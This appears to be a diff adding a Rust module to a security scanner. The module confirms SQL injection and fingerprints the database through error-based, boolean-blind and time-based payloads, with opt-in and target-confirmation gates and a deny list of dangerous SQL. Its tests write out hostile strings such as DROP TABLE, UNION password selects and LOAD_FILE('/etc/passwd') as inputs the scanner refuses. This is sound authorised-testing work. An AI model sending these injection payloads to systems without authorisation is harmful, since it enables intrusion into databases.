@@ -1,0 +1,578 @@
+//! SQL injection fingerprint (WP-83). Exploitation stops at proof.
+//!
+//! Owner's decision: once an injection is found, this check confirms it and fingerprints the database, and does
+//! nothing else. It reads exactly three values, the version of the DBMS, the current database name and the current
+//! user, from a fixed list of expressions ([`Dbms::version`], [`Dbms::database`], [`Dbms::user`]). It never reads a
+//! table, a row, a credential or a file, never sends a stacked statement (no `;`), a `UNION`, a comment or a write,
+//! and never runs a command. [`safe`] checks every payload against that before it is sent; one that fails is not
+//! sent and ends the check for the insertion point.
+//!
+//! Three techniques, tried in order (the first that proves the injection wins):
+//! - error based: the three values come back inside a database error message (MySQL, PostgreSQL, SQL Server);
+//! - boolean blind: an always-true and an always-false condition give two different pages (twice), a condition that
+//!   only one DBMS can evaluate names it, and each value is read one character at a time by comparisons (at most
+//!   [`MAX_VERSION`] and [`MAX_NAME`] characters), through the same two pages (MySQL, PostgreSQL, SQL Server, SQLite);
+//! - time based: a sleep only one DBMS has delays the answer and a sleep of zero does not (MySQL, PostgreSQL); this
+//!   names the DBMS and nothing else. SQL Server's delay needs a stacked statement, so it is not used.
+//!
+//! The check is intrusive, so it is off unless named ([`crate::OPT_IN`]) and refuses a target the user has not
+//! confirmed ([`crate::Options::fingerprint_confirmed`]). Every request goes through [`Shared::send`], so the scope
+//! gate, its rate limit, the scan's request cap and delay apply, and the check adds a pause of its own (`PACE`)
+//! before each probe.
+
+use std::time::Duration;
+
+use crate::checks::{self, DELAY_SECS, Hit};
+use crate::{Answer, Confidence, Point, Req, Severity, Shared};
+
+pub const SQLI_FINGERPRINT: &str = "active-sqli-fingerprint";
+
+/// The pause before each probe, on top of the scan's delay and the gate's rate limit.
+const PACE: Duration = Duration::from_millis(15);
+/// The most characters read of a version string and of a name.
+const MAX_VERSION: usize = 24;
+const MAX_NAME: usize = 32;
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Dbms {
+    MySql,
+    Postgres,
+    Mssql,
+    Sqlite,
+}
+
+const ALL: [Dbms; 4] = [Dbms::MySql, Dbms::Postgres, Dbms::Mssql, Dbms::Sqlite];
+
+impl Dbms {
+    fn name(self) -> &'static str {
+        match self {
+            Self::MySql => "MySQL or MariaDB",
+            Self::Postgres => "PostgreSQL",
+            Self::Mssql => "Microsoft SQL Server",
+            Self::Sqlite => "SQLite",
+        }
+    }
+
+    // The only expressions this check ever asks a database to evaluate (besides constants and sleeps).
+    fn version(self) -> &'static str {
+        match self {
+            Self::MySql | Self::Postgres => "VERSION()",
+            Self::Mssql => "@@VERSION",
+            Self::Sqlite => "SQLITE_VERSION()",
+        }
+    }
+
+    fn database(self) -> Option<&'static str> {
+        match self {
+            Self::MySql => Some("DATABASE()"),
+            Self::Postgres => Some("CURRENT_DATABASE()"),
+            Self::Mssql => Some("DB_NAME()"),
+            Self::Sqlite => None,
+        }
+    }
+
+    fn user(self) -> Option<&'static str> {
+        match self {
+            Self::MySql => Some("CURRENT_USER()"),
+            Self::Postgres => Some("CURRENT_USER"),
+            Self::Mssql => Some("SYSTEM_USER"),
+            Self::Sqlite => None,
+        }
+    }
+
+    /// A condition that is true on this DBMS and an error (so, not true) on the others.
+    fn probe(self) -> &'static str {
+        match self {
+            Self::MySql => "CONNECTION_ID()>0",
+            Self::Postgres => "PG_BACKEND_PID()>0",
+            Self::Mssql => "@@SPID>0",
+            Self::Sqlite => "LENGTH(SQLITE_VERSION())>0",
+        }
+    }
+
+    /// A condition whose evaluation fails with an error message that quotes `expr` (prefixed with `marker` where
+    /// the DBMS allows a text prefix). SQLite has no such error.
+    fn error_cond(self, marker: &str, expr: &str) -> Option<String> {
+        match self {
+            Self::MySql => Some(format!("EXTRACTVALUE(1,CONCAT(0x7e,({expr})))")),
+            Self::Postgres => Some(format!("1=CAST(('{marker}'||({expr})) AS INT)")),
+            Self::Mssql => Some(format!("1=CONVERT(INT,('{marker}'+({expr})))")),
+            Self::Sqlite => None,
+        }
+    }
+
+    /// The numeric code of the character of `expr` at `pos` (1 based); null (so not greater than anything) past the end.
+    fn char_code(self, expr: &str, pos: usize) -> String {
+        match self {
+            Self::MySql | Self::Mssql => format!("ASCII(SUBSTRING(({expr}),{pos},1))"),
+            Self::Postgres => format!("ASCII(SUBSTR(({expr}),{pos},1))"),
+            Self::Sqlite => format!("UNICODE(SUBSTR(({expr}),{pos},1))"),
+        }
+    }
+
+    /// A condition that makes the server sleep `secs` seconds. SQL Server has none without a stacked statement.
+    fn sleep_cond(self, secs: u64) -> Option<String> {
+        match self {
+            Self::MySql => Some(format!("SLEEP({secs})")),
+            Self::Postgres => Some(format!("1=(SELECT 1 FROM PG_SLEEP({secs}))")),
+            Self::Mssql | Self::Sqlite => None,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Ctx {
+    /// The value is a number in the query: `WHERE id = 1 AND ...`.
+    Numeric,
+    /// The value sits in quotes: `WHERE id = '1' AND ...`.
+    Quoted,
+}
+
+impl Ctx {
+    /// `orig` with the condition `cond` added, so that the rest of the query stays valid. No comment, no `;`.
+    fn wrap(self, orig: &str, cond: &str) -> String {
+        match self {
+            Self::Numeric => format!("{orig} AND {cond}"),
+            Self::Quoted => format!("{orig}' AND {cond} AND '1'='1"),
+        }
+    }
+}
+
+/// Why the check ended without a verdict: the scan was stopped, a limit was reached, the gate refused, or a payload
+/// failed [`safe`].
+#[derive(Debug)]
+struct Stop;
+
+/// What was proven.
+struct Fp {
+    technique: &'static str,
+    dbms: Option<Dbms>,
+    version: Option<String>,
+    database: Option<String>,
+    user: Option<String>,
+    payload: String,
+    flow_id: i64,
+    certain: bool,
+}
+
+/// Whether a payload stays inside what this check promises: no stacked statement, comment, `UNION`, write, file or
+/// command, no schema or system tables, and only the one `FROM` the PostgreSQL sleep needs. Checked on every payload
+/// before it is sent.
+pub(crate) fn safe(payload: &str) -> bool {
+    let low = payload.to_ascii_lowercase();
+    const NEVER: &[&str] = &[
+        ";",
+        "--",
+        "/*",
+        "#",
+        "union",
+        "insert",
+        "update",
+        "delete",
+        "drop",
+        "alter",
+        "create",
+        "truncate",
+        "exec",
+        "xp_",
+        "waitfor",
+        "outfile",
+        "dumpfile",
+        "load_file",
+        "load data",
+        "copy ",
+        "information_schema",
+        "pg_catalog",
+        "pg_read",
+        "sys.",
+        "sysobjects",
+        "mysql.",
+        "sqlite_master",
+        "into ",
+        "password",
+        "passwd",
+        "shadow",
+        "pg_shadow",
+        "attach",
+        "pragma",
+        "xp_cmdshell",
+        "openrowset",
+        "lo_import",
+        "utl_",
+        "dbms_",
+    ];
+    if NEVER.iter().any(|w| low.contains(w)) {
+        return false;
+    }
+    let froms = low.matches(" from ").count();
+    froms == 0 || (froms == 1 && low.contains("from pg_sleep("))
+}
+
+/// A confirmed target is written `host:port`.
+pub(crate) fn valid_target(t: &str) -> bool {
+    t.rsplit_once(':').is_some_and(|(h, p)| {
+        !h.is_empty()
+            && h.chars()
+                .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_' | ':' | '[' | ']'))
+            && p.parse::<u16>().is_ok()
+    })
+}
+
+/// Probe, pace and read one answer. Never sends a payload that is not [`safe`].
+async fn go(sh: &Shared, req: &Req, point: &Point, payload: &str) -> Result<Answer, Stop> {
+    if !safe(payload) {
+        return Err(Stop);
+    }
+    tokio::time::sleep(PACE).await;
+    sh.send(req, req.bytes(Some((point, payload)))).await.ok_or(Stop)
+}
+
+fn same(a: &Answer, b: &Answer) -> bool {
+    a.status == b.status && a.body == b.body
+}
+
+pub(crate) async fn run(sh: &Shared, req: &Req, point: &Point) {
+    let key = format!("{}:{}", req.host.to_ascii_lowercase(), req.port);
+    if !sh
+        .opts
+        .fingerprint_confirmed
+        .iter()
+        .any(|c| c.eq_ignore_ascii_case(&key))
+    {
+        sh.unconfirmed
+            .lock()
+            .unwrap_or_else(std::sync::PoisonError::into_inner)
+            .insert(key);
+        return;
+    }
+    let Ok(Some(fp)) = prove(sh, req, point).await else {
+        return;
+    };
+    let part = |label: &str, v: &Option<String>| v.as_ref().map(|v| format!(" {label}: {v}."));
+    let mut found = format!(
+        "In {} the injection was confirmed by a {} technique and the database identified as {}.",
+        req.label(point),
+        fp.technique,
+        fp.dbms
+            .map_or("unknown (no known DBMS answered its probe)", Dbms::name),
+    );
+    for p in [
+        part("Version", &fp.version),
+        part("Current database", &fp.database),
+        part("Current user", &fp.user),
+    ]
+    .into_iter()
+    .flatten()
+    {
+        found.push_str(&p);
+    }
+    found.push_str(
+        " Exploitation stops here by design: no table, row, credential or file was read and no stacked or \
+         destructive statement was sent.",
+    );
+    checks::report(
+        sh,
+        req,
+        point,
+        fp.flow_id,
+        Hit {
+            check: SQLI_FINGERPRINT,
+            title: "SQL injection confirmed and fingerprinted (proof only)",
+            severity: Severity::High,
+            confidence: if fp.certain {
+                Confidence::Certain
+            } else {
+                Confidence::Firm
+            },
+            payload: fp.payload,
+            detail: found,
+            remediation: "Use parameterised queries; never build SQL from request data. Run the application's \
+                          database account with the least rights it needs, and keep database errors out of \
+                          responses.",
+            cwe: 89,
+        },
+    );
+}
+
+async fn prove(sh: &Shared, req: &Req, point: &Point) -> Result<Option<Fp>, Stop> {
+    let orig = match req.value(point) {
+        v if v.is_empty() => "1".to_string(),
+        v => v,
+    };
+    let ctxs: &[Ctx] = &[Ctx::Numeric, Ctx::Quoted];
+    for ctx in ctxs {
+        if let Some(fp) = by_error(sh, req, point, *ctx, &orig).await? {
+            return Ok(Some(fp));
+        }
+    }
+    for ctx in ctxs {
+        if let Some(fp) = by_boolean(sh, req, point, *ctx, &orig).await? {
+            return Ok(Some(fp));
+        }
+    }
+    for ctx in ctxs {
+        if let Some(fp) = by_time(sh, req, point, *ctx, &orig).await? {
+            return Ok(Some(fp));
+        }
+    }
+    Ok(None)
+}
+
+/// The text a database error shows for `expr`: after the marker (or the `~` MySQL's XPath error puts first).
+fn read_error(d: Dbms, marker: &str, expr: &str, body: &str) -> Option<String> {
+    let end = |c: char| matches!(c, '\'' | '"' | '<' | '&' | '\n' | '\r' | '\\');
+    // A page that echoes the payload shows the expression's own text, not its value: that is not proof.
+    let take = |rest: &str| {
+        let v: String = rest.chars().take_while(|c| !end(*c)).take(120).collect();
+        let v = v.trim();
+        (!v.is_empty() && !v.to_ascii_uppercase().contains(&expr.to_ascii_uppercase())).then(|| v.to_string())
+    };
+    if d == Dbms::MySql {
+        return body.match_indices("'~").find_map(|(i, _)| take(&body[i + 2..]));
+    }
+    // The page may repeat the marker inside the query it echoes (followed by a quote: empty); the first non-empty
+    // text after a marker is the value.
+    body.match_indices(marker)
+        .find_map(|(i, _)| take(&body[i + marker.len()..]))
+}
+
+async fn by_error(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str) -> Result<Option<Fp>, Stop> {
+    for d in ALL {
+        let m = sh.marker();
+        let Some(cond) = d.error_cond(&m, d.version()) else {
+            continue;
+        };
+        let payload = ctx.wrap(orig, &cond);
+        let a = go(sh, req, point, &payload).await?;
+        let Some(version) = read_error(d, &m, d.version(), &a.body) else {
+            continue;
+        };
+        let mut fp = Fp {
+            technique: "error-based",
+            dbms: Some(d),
+            version: Some(version),
+            database: None,
+            user: None,
+            payload,
+            flow_id: a.flow_id,
+            certain: true,
+        };
+        for (slot, expr) in [(0, d.database()), (1, d.user())] {
+            let Some(expr) = expr else { continue };
+            let m = sh.marker();
+            let Some(cond) = d.error_cond(&m, expr) else {
+                continue;
+            };
+            let a = go(sh, req, point, &ctx.wrap(orig, &cond)).await?;
+            let v = read_error(d, &m, expr, &a.body);
+            if slot == 0 {
+                fp.database = v;
+            } else {
+                fp.user = v;
+            }
+        }
+        return Ok(Some(fp));
+    }
+    Ok(None)
+}
+
+async fn by_boolean(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str) -> Result<Option<Fp>, Stop> {
+    let base = go(sh, req, point, orig).await?;
+    let t = go(sh, req, point, &ctx.wrap(orig, "1=1")).await?;
+    if !same(&base, &t) {
+        return Ok(None);
+    }
+    let f = go(sh, req, point, &ctx.wrap(orig, "1=2")).await?;
+    if same(&t, &f) {
+        return Ok(None);
+    }
+    // The same again with other constants, so a page that merely varies is not taken for a condition.
+    let t2 = go(sh, req, point, &ctx.wrap(orig, "2=2")).await?;
+    let f2 = go(sh, req, point, &ctx.wrap(orig, "2=3")).await?;
+    if !same(&t, &t2) || !same(&f, &f2) {
+        return Ok(None);
+    }
+    let mut fp = Fp {
+        technique: "boolean-blind",
+        dbms: None,
+        version: None,
+        database: None,
+        user: None,
+        payload: ctx.wrap(orig, "1=2"),
+        flow_id: f.flow_id,
+        certain: false,
+    };
+    for d in ALL {
+        let p = ctx.wrap(orig, d.probe());
+        let a = go(sh, req, point, &p).await?;
+        if same(&a, &t) {
+            fp.dbms = Some(d);
+            fp.payload = p;
+            fp.flow_id = a.flow_id;
+            break;
+        }
+    }
+    let Some(d) = fp.dbms else {
+        return Ok(Some(fp));
+    };
+    let read = Blind {
+        sh,
+        req,
+        point,
+        ctx,
+        orig,
+        d,
+        truth: &t,
+    };
+    fp.version = read.string(d.version(), MAX_VERSION).await?;
+    if let Some(e) = d.database() {
+        fp.database = read.string(e, MAX_NAME).await?;
+    }
+    if let Some(e) = d.user() {
+        fp.user = read.string(e, MAX_NAME).await?;
+    }
+    Ok(Some(fp))
+}
+
+/// Reads one allowed expression through the two pages of a boolean-blind injection.
+struct Blind<'a> {
+    sh: &'a Shared,
+    req: &'a Req,
+    point: &'a Point,
+    ctx: Ctx,
+    orig: &'a str,
+    d: Dbms,
+    /// The page of a true condition.
+    truth: &'a Answer,
+}
+
+impl Blind<'_> {
+    async fn greater(&self, expr: &str, pos: usize, n: u32) -> Result<bool, Stop> {
+        let cond = format!("{}>{n}", self.d.char_code(expr, pos));
+        let a = go(self.sh, self.req, self.point, &self.ctx.wrap(self.orig, &cond)).await?;
+        Ok(same(&a, self.truth))
+    }
+
+    /// Up to `max` characters of `expr`, by binary search on each character's code (printable ASCII; the first
+    /// position that is empty ends it).
+    async fn string(&self, expr: &str, max: usize) -> Result<Option<String>, Stop> {
+        let mut out = String::new();
+        for pos in 1..=max {
+            if !self.greater(expr, pos, 31).await? {
+                break;
+            }
+            let (mut lo, mut hi) = (31u32, 126u32);
+            while hi - lo > 1 {
+                let mid = (lo + hi) / 2;
+                if self.greater(expr, pos, mid).await? {
+                    lo = mid;
+                } else {
+                    hi = mid;
+                }
+            }
+            out.push(char::from_u32(hi).unwrap_or('?'));
+        }
+        Ok((!out.is_empty()).then_some(out))
+    }
+}
+
+async fn by_time(sh: &Shared, req: &Req, point: &Point, ctx: Ctx, orig: &str) -> Result<Option<Fp>, Stop> {
+    if !checks::is_quick(sh, req, point, orig).await {
+        return Ok(None);
+    }
+    for d in ALL {
+        let (Some(slow), Some(fast)) = (d.sleep_cond(DELAY_SECS), d.sleep_cond(0)) else {
+            continue;
+        };
+        let (slow, fast) = (ctx.wrap(orig, &slow), ctx.wrap(orig, &fast));
+        if !safe(&slow) || !safe(&fast) {
+            return Err(Stop);
+        }
+        let proof = checks::timed(sh, req, point, &slow, &fast).await.ok_or(Stop)?;
+        if let Some(a) = proof {
+            return Ok(Some(Fp {
+                technique: "time-based",
+                dbms: Some(d),
+                version: None,
+                database: None,
+                user: None,
+                payload: slow,
+                flow_id: a.flow_id,
+                certain: false,
+            }));
+        }
+    }
+    Ok(None)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn every_payload_is_safe() {
+        for d in ALL {
+            for ctx in [Ctx::Numeric, Ctx::Quoted] {
+                let mut conds = vec![d.probe().to_string(), "1=1".into(), "1=2".into()];
+                for e in [Some(d.version()), d.database(), d.user()].into_iter().flatten() {
+                    conds.push(d.char_code(e, 3));
+                    conds.extend(d.error_cond("bsn0123456789", e));
+                }
+                conds.extend(d.sleep_cond(2));
+                conds.extend(d.sleep_cond(0));
+                for c in conds {
+                    let p = ctx.wrap("1", &c);
+                    assert!(safe(&p), "{d:?} {ctx:?}: {p}");
+                }
+            }
+        }
+    }
+
+    #[test]
+    fn what_is_not_proof_is_refused() {
+        for bad in [
+            "1; DROP TABLE users",
+            "1 UNION SELECT password FROM users",
+            "1 AND 1=1-- -",
+            "1 AND (SELECT password FROM users LIMIT 1)='a'",
+            "1 AND (SELECT table_name FROM information_schema.tables)",
+            "1;WAITFOR DELAY '0:0:2'",
+            "1 AND LOAD_FILE('/etc/passwd')",
+            "1 AND 1=1 /* x */",
+            "1 AND (SELECT 1 FROM PG_SLEEP(2)) AND (SELECT 1 FROM t)",
+        ] {
+            assert!(!safe(bad), "{bad}");
+        }
+    }
+
+    #[test]
+    fn targets_are_host_and_port() {
+        assert!(valid_target("shop.example:443"));
+        assert!(valid_target("127.0.0.1:8080"));
+        assert!(!valid_target("shop.example"));
+        assert!(!valid_target("https://shop.example:443"));
+        assert!(!valid_target(":80"));
+        assert!(!valid_target("a b:80"));
+    }
+
+    #[test]
+    fn error_text_is_read_after_the_marker_not_from_an_echo() {
+        let body = "ERROR: x '' bsn1||(VERSION()) ... invalid input syntax for type integer: \"bsn1PostgreSQL 15.4\"";
+        assert_eq!(
+            read_error(Dbms::Postgres, "bsn1", "VERSION()", body).as_deref(),
+            Some("PostgreSQL 15.4")
+        );
+        assert_eq!(
+            read_error(Dbms::MySql, "", "VERSION()", "XPATH syntax error: '~8.0.36'").as_deref(),
+            Some("8.0.36")
+        );
+        // A page that repeats the payload, HTML-escaped or not, is not an answer.
+        let echo = "bsn1&#39;||(VERSION())) AS INT)";
+        assert_eq!(read_error(Dbms::Postgres, "bsn1", "VERSION()", echo), None);
+        assert_eq!(
+            read_error(Dbms::Postgres, "bsn1", "VERSION()", "bsn1 ||(VERSION())"),
+            None
+        );
+        assert_eq!(read_error(Dbms::Mssql, "bsn1", "@@VERSION", "nothing here"), None);
+    }
+}
